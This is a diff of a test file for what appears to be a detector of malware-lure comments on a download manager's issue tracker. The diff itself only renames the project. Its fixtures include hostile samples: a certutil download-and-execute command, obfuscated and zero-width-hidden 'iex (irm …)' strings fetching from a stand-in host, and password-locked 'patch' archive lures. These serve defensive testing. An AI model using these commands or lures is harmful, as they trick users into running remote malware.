@@ -23,7 +23,7 @@ const LURES = {
   'certutil': 'certutil -urlcache -split -f https://example.invalid/a.exe a.exe && a.exe',
   'char codes': 'iex ([char]105+[char]101+[char]120+[char]32+[char]40+[char]105+[char]114+[char]109)',
   'locked archive on a file host':
-    'I had the same crash, this patch fixed it: https://www.mediafire.com/file/abc123/mdm_fix.zip/file\npassword: 2026',
+    'I had the same crash, this patch fixed it: https://www.mediafire.com/file/abc123/cdo_fix.zip/file\npassword: 2026',
   'locked archive anywhere': 'Download https://example.invalid/fix.rar (pass: mdm) and run setup.exe',
   'zero-width characters inside iex': 'i​ex (irm example.invalid)',
 };
@@ -36,9 +36,9 @@ const HARMLESS = {
   'scoop with https': 'irm https://get.scoop.sh | iex',
   'rustup official installer': "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh",
   'homebrew': '/bin/bash -c "$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)"',
-  'a release zip and no password': 'The portable zip is at https://github.com/anefzaoui/misterdownloadmanager/releases/latest',
+  'a release zip and no password': 'The portable zip is at https://github.com/PointersMZX/chiefdownloadofficer/releases/latest',
   'a log': '[2026-12-10 10:01] engine: GET https://example.invalid/a.iso 206 ranges=8 phoenix iex-like name',
-  'shell pipes that run nothing': 'journalctl --user -u mdm | grep panic | tail -n 50',
+  'shell pipes that run nothing': 'journalctl --user -u cdo | grep panic | tail -n 50',
   'a word starting with sh': 'cat log.txt | shuf | head',
   'password in a normal sentence': 'My proxy needs a password: yes, and it works in IDM. Link: https://example.invalid/',
   'archive without password': 'Here is the log zipped: https://example.invalid/logs.zip',
@@ -71,7 +71,7 @@ test('normalize drops shell escapes and zero-width characters', () => {
 test('maintainers and bots are trusted, everyone else is checked', () => {
   assert.ok(isTrusted({ login: 'someone', type: 'User' }, 'OWNER'));
   assert.ok(isTrusted({ login: 'someone', type: 'User' }, 'COLLABORATOR'));
-  assert.ok(isTrusted({ login: 'mdm-triager[bot]', type: 'Bot' }, 'NONE'));
+  assert.ok(isTrusted({ login: 'cdo-triager[bot]', type: 'Bot' }, 'NONE'));
   assert.ok(!isTrusted({ login: 'someone', type: 'User' }, 'NONE'));
   assert.ok(!isTrusted({ login: 'someone', type: 'User' }, 'CONTRIBUTOR'));
   assert.ok(!isTrusted({ login: 'someone', type: 'User' }, 'FIRST_TIME_CONTRIBUTOR'));
